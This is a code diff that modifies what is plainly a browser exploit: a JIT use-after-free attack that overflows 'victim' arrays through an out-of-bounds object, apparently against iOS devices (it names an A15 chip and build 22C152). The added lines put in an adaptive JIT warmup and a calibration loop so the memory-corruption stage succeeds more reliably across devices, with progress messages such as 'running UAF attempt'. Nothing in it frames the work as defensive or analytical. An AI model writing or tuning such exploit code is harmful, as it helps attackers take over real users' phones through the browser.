@@ -3432,12 +3432,24 @@ const device_chipset = {
         let otherGlobalObject = document.body.appendChild(iframe_elem).contentWindow;
         let z = new otherGlobalObject.Array(1);
 
+        // === device-adaptive JIT warmup (fix for "overlong_victims=0") ===
+        // The original code warms up with a fixed 2x10000-iteration loop and a
+        // fixed 1100 ms JIT wait. On some devices/builds (e.g. A15 on 22C152)
+        // the tier-up never happens in time, no victim array overflows and
+        // check_victim() fails with overlong_victims=0. We now:
+        //   1. measure the warmup cost once,
+        //   2. retry with progressively larger warmups (x2 each step),
+        //   3. only then run the real UAF attempt with the calibrated warmup.
+        const jit_warmup_steps = [10000, 20000, 40000, 80000];
+        let jit_warmup_iters = jit_warmup_steps[0];
+        let jit_wait_ms = wait_for_jit_compilation_ms;
+
         otherGlobalObject.dopush_contigious = (x) => {
             x.push(1.1,z,2,3,4,5,6,7,8,9,1,2,3,4,5,6,1.1,z,2,3,4,5,6,7,8,9,1,2,3,4,5,6,1.1,z,2,3,4,5,6,7,8,9,1,2,3,4,5,6,1.1,z,2,3,4,5,6,7,8,9,1,2,3,4,5,6,1.1,z,2,3,4,5,6,7,8,9,1,2,3,4,5,6);
         }
 
-        otherGlobalObject.dontjitme_contigious = () => {
-            for (let i = 0; i < 10000; i++){
+        otherGlobalObject.dontjitme_contigious = (iters) => {
+            for (let i = 0; i < iters; i++){
                 let regexp = new otherGlobalObject.RegExp('a', 'g');
                 let a = new otherGlobalObject.String('a');
                 let magic = a.match(regexp);
@@ -3449,8 +3461,8 @@ const device_chipset = {
             x.push(1.1,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0);
         }
 
-        const dontjitme_float = () => {
-            for (let i = 0; i < 10000; i++){
+        const dontjitme_float = (iters) => {
+            for (let i = 0; i < iters; i++){
                 let arr = new Array(1);
                 arr[0] = 1.1;
                 dopush_float(arr);
@@ -3485,10 +3497,53 @@ const device_chipset = {
             return newmagic;
         }
 
-        otherGlobalObject.dontjitme_contigious();
-        dontjitme_float();
+        // === calibration loop: find a warmup that actually tiers up JIT ===
+        const calibrate = () => {
+            const t0 = performance.now();
+            otherGlobalObject.dontjitme_contigious(jit_warmup_iters);
+            dontjitme_float(jit_warmup_iters);
+            const warm_ms = Math.round(performance.now() - t0);
+            return sleep(jit_wait_ms).then(() => {
+                otherGlobalObject.domagic(); null;
+                the_oob_object.splice(30,0,1,2,3,4,5,6,7);
+                let overlong = 0;
+                for (let j = 0; j < victim_cursor; j++) {
+                    if (victim_list[j].length > (victim_array_allocation_size*10)) overlong++;
+                }
+                print("[stage1: calib] warmup=" + jit_warmup_iters +
+                      " (" + warm_ms + "ms) wait=" + jit_wait_ms +
+                      "ms overlong=" + overlong);
+                if (overlong >= 1) return true;
+                return false;
+            });
+        };
 
-        return sleep(wait_for_jit_compilation_ms).then(() => {
+        const calib_step = () => {
+            return calibrate().then((ok) => {
+                if (ok) return true;
+                const idx = jit_warmup_steps.indexOf(jit_warmup_iters);
+                if (idx >= 0 && idx < jit_warmup_steps.length - 1) {
+                    jit_warmup_iters = jit_warmup_steps[idx + 1];
+                    return calib_step();
+                }
+                // last resort: double the wait instead of the warmup
+                if (jit_wait_ms < 8000) {
+                    jit_wait_ms *= 2;
+                    return calib_step();
+                }
+                return false;
+            });
+        };
+
+        return calib_step().then((jit_ok) => {
+            if (!jit_ok) {
+                print("[stage1: fail] JIT never compiled after warmup escalation " +
+                      "(up to " + jit_warmup_iters + " iters, wait " + jit_wait_ms +
+                      "ms). Check Low Power Mode / battery saver, then retry.");
+                return false;
+            }
+            print("[stage1: calib] JIT confirmed compiling, warmup=" + jit_warmup_iters +
+                  " wait=" + jit_wait_ms + "ms — running UAF attempt");
 
             let debug_1 = otherGlobalObject.domagic(); null;
 
